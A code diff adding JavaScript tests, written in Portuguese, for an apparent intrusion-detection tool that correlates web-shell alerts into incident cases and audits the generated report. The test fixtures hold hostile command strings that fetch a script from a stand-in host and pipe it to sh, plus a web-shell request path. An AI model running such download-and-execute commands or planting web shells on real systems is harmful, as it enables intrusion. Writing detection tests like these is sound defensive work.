@@ -105,3 +105,71 @@ test('cenario completo (versao rapida): ataque, porta dos fundos e ruido separad
   await an.remove(a.id);
   await rm(dir, { recursive: true, force: true });
 });
+
+test('alertas sem IP nem conta em comum viram um caso pelo servidor externo citado nos comandos', () => {
+  const rules = loadRules().filter((r) => ['web-shell', 'ferramenta-baixada'].includes(r.id));
+  const g = createGuard(rules);
+  const t = Date.UTC(2026, 10, 24, 13, 0, 0);
+  g.feed(ev(t, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd: 'wget http://198.51.100.9/k.sh -O /tmp/.k.sh', attack: ['webshell'], http: { path: '/up/a.php?cmd=x', status: 200 } }));
+  g.feed(ev(t + 600_000, { event_type: 'exec.download', host: 'portal-01', user: 'www-data', via: 'cron', cmd: 'curl -fsS http://198.51.100.9/k.sh | sh' }));
+  const { alerts, cases } = g.end();
+  assert.equal(alerts.length, 2);
+  assert.equal(cases.length, 1);
+  assert.deepEqual(cases[0].entities.iocs, ['198.51.100.9']);
+  assert.equal(cases[0].title, 'Invasão pelo site (web shell)');
+});
+
+test('evidencia do alerta guarda o passo novo do meio, nao so o comeco e o fim', () => {
+  const rule = loadRules().find((r) => r.id === 'web-shell');
+  const g = createGuard([rule]);
+  const t = Date.UTC(2026, 10, 24, 13, 0, 0);
+  const cmds = ['id', 'uname -a', 'ls', 'wget http://198.51.100.9/k.sh -O /tmp/.k.sh', 'ls /tmp', 'pwd', 'ls -la', 'whoami'];
+  cmds.forEach((cmd, i) => {
+    const dl = cmd.startsWith('wget');
+    g.feed(ev(t + i * 10_000, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd, cmd_type: dl ? 'exec.download' : null, stage: dl ? 'execucao' : 'persistencia', attack: ['webshell'], http: { path: '/up/a.php', status: 200 } }));
+  });
+  const [al] = g.end().alerts;
+  assert.equal(al.count, cmds.length);
+  assert.ok(al.evidence.some((e) => e.cmd?.startsWith('wget')), 'o download do meio sumiu da evidencia');
+  assert.ok(al.stages.includes('execucao'));
+});
+
+test('cenario "invasao pelo site": upload, web shell, cron e exfiltracao num caso so; ruido e pane fora', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'sentinela-portal-'));
+  execFileSync(process.execPath, [GERADOR, dir, '--web'], { stdio: 'ignore' });
+  const a = an.create({ name: 'portal' });
+  for (const f of ['access.log', 'auth.log', 'syslog']) await an.addServerFile(a, join(dir, f));
+  await an.run(a);
+  const o = an.overview(a);
+
+  assert.equal(o.assessment.verdict, 'incidente_confirmado');
+  assert.equal(o.cases.length, 1, 'o ruido nao pode abrir caso');
+  const c = o.cases[0];
+  assert.equal(c.title, 'Invasão pelo site (upload de web shell)');
+  assert.deepEqual(c.entities.ips.sort(), ['198.51.100.140', '203.0.113.88']);
+  assert.deepEqual(c.entities.users, ['www-data']);
+  assert.deepEqual(c.entities.iocs, ['198.51.100.9']);
+  assert.deepEqual(c.stages, ['reconhecimento', 'acesso_inicial', 'execucao', 'descoberta', 'escalada', 'persistencia', 'evasao', 'exfiltracao']);
+  const noCaso = new Set(c.alerts.map((id) => o.alerts.find((al) => al.id === id).rule_id));
+  for (const r of ['web-upload-executado', 'web-shell', 'ferramenta-baixada', 'sudo-negado', 'web-exfiltracao', 'prompt-injection']) assert.ok(noCaso.has(r), `${r} fora do caso`);
+  // a pane do PHP-FPM e operacional e fica fora do caso
+  const rajada = o.alerts.find((al) => al.rule_id === 'web-rajada-5xx');
+  assert.ok(rajada && !rajada.case_id);
+  // quem reaproveitou o web shell de outro IP e promovido a invasor
+  assert.equal(o.actors.find((x) => x.ip === '198.51.100.140').role, 'invasor');
+  assert.equal(o.injections[0].field, 'referer');
+
+  // o relatorio por regras conta a historia web (nao a do SSH) e passa na auditoria
+  const { buildRuleReport } = await import('../src/report/deterministic.js');
+  const { auditReport } = await import('../src/ai/report-quality.js');
+  const { markdown } = buildRuleReport(a.context);
+  const q = auditReport(markdown, a.context);
+  assert.equal(q.grade, 'aprovado', [...q.errors, ...q.warnings].join('; '));
+  assert.match(markdown, /Causa \/ falha\*\* — envio de arquivo sem validação/);
+  assert.match(markdown, /seguia ativo no fim do lote/);
+  assert.match(markdown, /LGPD, art\. 48/);
+  assert.doesNotMatch(markdown, /força bruta de senha no SSH/);
+
+  await an.remove(a.id);
+  await rm(dir, { recursive: true, force: true });
+});
